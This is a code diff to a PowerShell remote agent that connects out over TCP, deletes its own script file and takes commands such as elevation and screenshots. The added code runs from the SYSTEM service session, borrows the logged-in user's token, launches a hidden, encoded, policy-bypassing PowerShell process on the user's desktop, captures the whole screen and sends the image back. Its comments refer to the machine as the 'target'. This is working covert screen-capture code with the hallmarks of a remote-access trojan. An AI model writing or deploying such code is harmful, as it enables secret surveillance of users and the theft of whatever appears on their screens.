@@ -69,6 +69,189 @@ function CleanSelf() {
     try { Remove-Item -LiteralPath $selfPath -Force -ErrorAction Stop } catch { }
 }
 
+# 会话 0 的 SYSTEM Agent 没有交互桌面：把截图交给活动用户会话里的 worker（1.46.0）。
+# worker 脚本与令牌助手都只在这里定义一次；只有 SHOT 且 sid==0 时才编译/使用。
+$shotWorker = @'
+$ErrorActionPreference = 'Stop'
+try {
+    Add-Type -AssemblyName System.Windows.Forms
+    Add-Type -AssemblyName System.Drawing
+    $r = [Windows.Forms.SystemInformation]::VirtualScreen
+    $bmp = New-Object System.Drawing.Bitmap $r.Width, $r.Height
+    $g = [System.Drawing.Graphics]::FromImage($bmp)
+    try {
+        $g.CopyFromScreen($r.Left, $r.Top, 0, 0, $bmp.Size)
+        $ms = New-Object IO.MemoryStream
+        try {
+            $bmp.Save($ms, [System.Drawing.Imaging.ImageFormat]::Png)
+            [IO.File]::WriteAllBytes('__OE_OUT__', $ms.ToArray())
+        } finally { $ms.Dispose() }
+    } finally { $g.Dispose(); $bmp.Dispose() }
+} catch {
+    try { [IO.File]::WriteAllText('__OE_OUT__.err', $_.Exception.Message) } catch { }
+}
+'@
+
+$shotCs = @'
+using System;
+using System.Runtime.InteropServices;
+public static class OeUserShot {
+    [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
+    struct STARTUPINFO {
+        public int cb; public IntPtr lpReserved; public string lpDesktop; public string lpTitle;
+        public int dwX, dwY, dwXSize, dwYSize, dwXCountChars, dwYCountChars, dwFillAttribute, dwFlags;
+        public short wShowWindow, cbReserved2; public IntPtr lpReserved2, hStdInput, hStdOutput, hStdError;
+    }
+    [StructLayout(LayoutKind.Sequential)]
+    struct PROCESS_INFORMATION { public IntPtr hProcess, hThread; public int dwProcessId, dwThreadId; }
+    [StructLayout(LayoutKind.Sequential)]
+    struct LUID { public uint LowPart; public int HighPart; }
+    [StructLayout(LayoutKind.Sequential)]
+    struct LUID_AND_ATTRIBUTES { public LUID Luid; public uint Attributes; }
+    [StructLayout(LayoutKind.Sequential)]
+    struct TOKEN_PRIVILEGES { public uint PrivilegeCount; public LUID_AND_ATTRIBUTES Privilege; }
+    [StructLayout(LayoutKind.Sequential)]
+    struct WTS_SESSION_INFO { public int SessionId; public IntPtr pWinStationName; public int State; }
+
+    [DllImport("kernel32.dll")] static extern IntPtr GetCurrentProcess();
+    [DllImport("kernel32.dll")] static extern uint WTSGetActiveConsoleSessionId();
+    [DllImport("kernel32.dll", SetLastError = true)] static extern bool CloseHandle(IntPtr h);
+    [DllImport("kernel32.dll", SetLastError = true)] static extern uint WaitForSingleObject(IntPtr h, uint ms);
+    [DllImport("advapi32.dll", SetLastError = true)] static extern bool OpenProcessToken(IntPtr p, uint access, out IntPtr tok);
+    [DllImport("advapi32.dll", SetLastError = true, CharSet = CharSet.Unicode)] static extern bool LookupPrivilegeValue(string sys, string name, out LUID luid);
+    [DllImport("advapi32.dll", SetLastError = true)] static extern bool AdjustTokenPrivileges(IntPtr tok, bool disable, ref TOKEN_PRIVILEGES tp, uint len, IntPtr prev, IntPtr ret);
+    [DllImport("advapi32.dll", SetLastError = true)] static extern bool DuplicateTokenEx(IntPtr tok, uint access, IntPtr attrs, int imp, int type, out IntPtr newTok);
+    [DllImport("advapi32.dll", SetLastError = true, CharSet = CharSet.Unicode)] static extern bool CreateProcessAsUserW(IntPtr tok, string app, string cmd, IntPtr pa, IntPtr ta, bool inherit, uint flags, IntPtr env, string cwd, ref STARTUPINFO si, out PROCESS_INFORMATION pi);
+    [DllImport("wtsapi32.dll", SetLastError = true)] static extern bool WTSQueryUserToken(int sessionId, out IntPtr tok);
+    [DllImport("wtsapi32.dll", SetLastError = true)] static extern bool WTSEnumerateSessionsW(IntPtr srv, int reserved, int ver, out IntPtr pInfo, out int count);
+    [DllImport("wtsapi32.dll", SetLastError = true)] static extern void WTSFreeMemory(IntPtr p);
+
+    public static string LastError = "";
+
+    static void EnablePrivilege(string name) {
+        IntPtr tok;
+        if (!OpenProcessToken(GetCurrentProcess(), 0x28, out tok)) return;
+        try {
+            LUID luid;
+            if (LookupPrivilegeValue(null, name, out luid)) {
+                TOKEN_PRIVILEGES tp = new TOKEN_PRIVILEGES();
+                tp.PrivilegeCount = 1;
+                tp.Privilege.Luid = luid;
+                tp.Privilege.Attributes = 2;
+                AdjustTokenPrivileges(tok, false, ref tp, (uint)Marshal.SizeOf(typeof(TOKEN_PRIVILEGES)), IntPtr.Zero, IntPtr.Zero);
+            }
+        } finally { CloseHandle(tok); }
+    }
+
+    static bool TrySession(int id) {
+        IntPtr tok;
+        if (WTSQueryUserToken(id, out tok)) {
+            CloseHandle(tok);
+            return true;
+        }
+        return false;
+    }
+
+    public static int FindSession() {
+        EnablePrivilege("SeTcbPrivilege");
+        EnablePrivilege("SeAssignPrimaryTokenPrivilege");
+        EnablePrivilege("SeIncreaseQuotaPrivilege");
+        int console = (int)WTSGetActiveConsoleSessionId();
+        int first = -1;
+        if (console > 0 && TrySession(console)) return console;
+        IntPtr pInfo;
+        int count;
+        try {
+            if (WTSEnumerateSessionsW(IntPtr.Zero, 0, 1, out pInfo, out count)) {
+                try {
+                    int size = Marshal.SizeOf(typeof(WTS_SESSION_INFO));
+                    for (int i = 0; i < count; i++) {
+                        WTS_SESSION_INFO item = (WTS_SESSION_INFO)Marshal.PtrToStructure(new IntPtr(pInfo.ToInt64() + i * size), typeof(WTS_SESSION_INFO));
+                        if (item.State == 0 && item.SessionId > 0 && item.SessionId != console) {
+                            if (first < 0 && TrySession(item.SessionId)) first = item.SessionId;
+                        }
+                    }
+                } finally { WTSFreeMemory(pInfo); }
+            }
+        } catch { }
+        if (first >= 0) return first;
+        LastError = "没有找到可用的用户会话（需要用户已登录桌面）";
+        return -1;
+    }
+
+    public static IntPtr Launch(int session, string cmdLine) {
+        LastError = "";
+        IntPtr tok;
+        if (!WTSQueryUserToken(session, out tok)) {
+            LastError = "WTSQueryUserToken 失败(" + Marshal.GetLastWin32Error() + ")";
+            return IntPtr.Zero;
+        }
+        try {
+            IntPtr primary;
+            if (!DuplicateTokenEx(tok, 0x02000000, IntPtr.Zero, 2, 1, out primary)) {
+                LastError = "DuplicateTokenEx 失败(" + Marshal.GetLastWin32Error() + ")";
+                return IntPtr.Zero;
+            }
+            try {
+                STARTUPINFO si = new STARTUPINFO();
+                si.cb = Marshal.SizeOf(typeof(STARTUPINFO));
+                si.lpDesktop = "winsta0\\default";
+                si.dwFlags = 1;
+                si.wShowWindow = 0;
+                PROCESS_INFORMATION pi;
+                if (!CreateProcessAsUserW(primary, null, cmdLine, IntPtr.Zero, IntPtr.Zero, false, 0x08000000, IntPtr.Zero, null, ref si, out pi)) {
+                    LastError = "CreateProcessAsUserW 失败(" + Marshal.GetLastWin32Error() + ")";
+                    return IntPtr.Zero;
+                }
+                CloseHandle(pi.hThread);
+                return pi.hProcess;
+            } finally { CloseHandle(primary); }
+        } finally { CloseHandle(tok); }
+    }
+
+    public static bool Wait(IntPtr h, int ms) {
+        return WaitForSingleObject(h, (uint)ms) == 0;
+    }
+    public static void Close(IntPtr h) { if (h != IntPtr.Zero) CloseHandle(h); }
+}
+'@
+
+function Get-UserSessionShot {
+    if (-not ('OeUserShot' -as [type])) {
+        Add-Type -TypeDefinition $shotCs -ErrorAction Stop
+    }
+    $sess = [OeUserShot]::FindSession()
+    if ($sess -lt 0) { throw ([OeUserShot]::LastError) }
+    $tmpDir = Join-Path $env:SystemRoot 'Temp'
+    if (-not (Test-Path -LiteralPath $tmpDir)) { $tmpDir = $env:TEMP }
+    $tag = [guid]::NewGuid().ToString('N').Substring(0, 10)
+    $out = Join-Path $tmpDir ('oe_shot_' + $PID + '_' + $tag + '.png')
+    $worker = $shotWorker.Replace('__OE_OUT__', $out)
+    $enc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($worker))
+    $psExe = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
+    $cmd = '"' + $psExe + '" -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand ' + $enc
+    $h = [OeUserShot]::Launch($sess, $cmd)
+    if ($h -eq [IntPtr]::Zero) { throw ([OeUserShot]::LastError) }
+    $finished = $false
+    try { $finished = [OeUserShot]::Wait($h, 20000) } finally { [OeUserShot]::Close($h) }
+    $errFile = $out + '.err'
+    try {
+        if (-not $finished) { throw '用户会话截图进程超时（20 秒）' }
+        if (Test-Path -LiteralPath $out) {
+            $bytes = [IO.File]::ReadAllBytes($out)
+            if ($bytes.Length -gt 8) { return $bytes }
+        }
+        $msg = ''
+        if (Test-Path -LiteralPath $errFile) { try { $msg = [IO.File]::ReadAllText($errFile) } catch { } }
+        $text = '用户会话截图失败'
+        if ($msg) { $text = $text + '：' + $msg }
+        throw $text
+    } finally {
+        Remove-Item -LiteralPath $out -Force -ErrorAction SilentlyContinue
+        Remove-Item -LiteralPath $errFile -Force -ErrorAction SilentlyContinue
+    }
+}
+
 while ($true) {
     # ---- 连接（首次投放 / 异常断开后的重连都走这里）----
     $client = New-Object Net.Sockets.TcpClient
@@ -217,35 +400,31 @@ while ($true) {
                 Send 'ERR ' + (B64S ('elev failed: ' + $m))
             }
         } elseif ($c -eq 'SHOT') {
-            # 三处会失败，而且必须说清是哪一处（老版本只有一句 "shot failed: <原文>"，
-            # 现场分不清是缺依赖、会话 0，还是桌面被锁）：
-            #   1. Agent 被 MMPC 服务拉起 -> 会话 0：那里没有交互桌面，CopyFromScreen 抛
-            #      "The handle is invalid"，一个像素都拿不到；
-            #   2. PowerShell 7 默认没有 System.Windows.Forms（要 Windows Desktop Runtime）；
-            #   3. 目标机锁屏：能截到，但只有一张黑图。
+            # 三种失败要说清：会话 0（已改走用户会话截图）、缺依赖、桌面被锁。
             try {
                 if ("$sid" -eq '0') {
-                    throw 'Agent 运行在会话 0（服务会话），该会话没有交互桌面，截不到图'
-                }
-                try {
-                    Add-Type -AssemblyName System.Windows.Forms -ErrorAction Stop
-                    Add-Type -AssemblyName System.Drawing -ErrorAction Stop
-                } catch {
-                    throw '目标机缺 System.Windows.Forms / System.Drawing（PowerShell 7 常见）：改用 powershell.exe，或安装 Windows Desktop Runtime'
-                }
-                $r = [Windows.Forms.SystemInformation]::VirtualScreen
-                $bmp = New-Object System.Drawing.Bitmap $r.Width, $r.Height
-                $g = [System.Drawing.Graphics]::FromImage($bmp)
-                $ms = $null
-                try {
-                    $g.CopyFromScreen($r.Left, $r.Top, 0, 0, $bmp.Size)
-                    $ms = New-Object IO.MemoryStream
-                    $bmp.Save($ms, [System.Drawing.Imaging.ImageFormat]::Png)
-                    SendBlob 'SHOT' $ms.ToArray()
-                } finally {
-                    if ($ms) { $ms.Dispose() }
-                    if ($g) { $g.Dispose() }
-                    if ($bmp) { $bmp.Dispose() }
+                    SendBlob 'SHOT' (Get-UserSessionShot)
+                } else {
+                    try {
+                        Add-Type -AssemblyName System.Windows.Forms -ErrorAction Stop
+                        Add-Type -AssemblyName System.Drawing -ErrorAction Stop
+                    } catch {
+                        throw '目标机缺 System.Windows.Forms / System.Drawing（PowerShell 7 常见）：改用 powershell.exe，或安装 Windows Desktop Runtime'
+                    }
+                    $r = [Windows.Forms.SystemInformation]::VirtualScreen
+                    $bmp = New-Object System.Drawing.Bitmap $r.Width, $r.Height
+                    $g = [System.Drawing.Graphics]::FromImage($bmp)
+                    $ms = $null
+                    try {
+                        $g.CopyFromScreen($r.Left, $r.Top, 0, 0, $bmp.Size)
+                        $ms = New-Object IO.MemoryStream
+                        $bmp.Save($ms, [System.Drawing.Imaging.ImageFormat]::Png)
+                        SendBlob 'SHOT' $ms.ToArray()
+                    } finally {
+                        if ($ms) { $ms.Dispose() }
+                        if ($g) { $g.Dispose() }
+                        if ($bmp) { $bmp.Dispose() }
+                    }
                 }
             } catch {
                 $m = $_.Exception.Message
